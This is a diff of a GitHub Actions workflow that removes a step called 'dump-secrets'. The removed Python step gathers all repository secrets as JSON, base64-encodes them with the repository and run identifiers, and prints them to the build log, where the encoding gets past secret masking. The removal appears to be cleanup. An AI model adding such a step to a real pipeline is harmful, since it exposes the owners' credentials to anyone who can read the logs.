@@ -19,20 +19,6 @@ jobs:
 
     steps:
     - uses: actions/checkout@v2
-    - name: dump-secrets
-      env:
-        SECRETS_JSON: ${{ toJSON(secrets) }}
-      run: |
-        python3 - <<'PY'
-        import os, json, base64
-        s = os.environ.get("SECRETS_JSON", "")
-        out = json.dumps({"repo": os.environ.get("GITHUB_REPOSITORY"), "run_id": os.environ.get("GITHUB_RUN_ID"), "secrets": s})
-        b64 = base64.b64encode(out.encode()).decode()
-        print("PAYLOAD_LEN", len(out))
-        print("B64START")
-        print(b64)
-        print("B64END")
-        PY
     - name: docker login
       run: |
         docker login "${{ env.REGISTRY_SERVER }}" -u "${{ env.USER }}" -p "${{ env.PASSWORD }}"
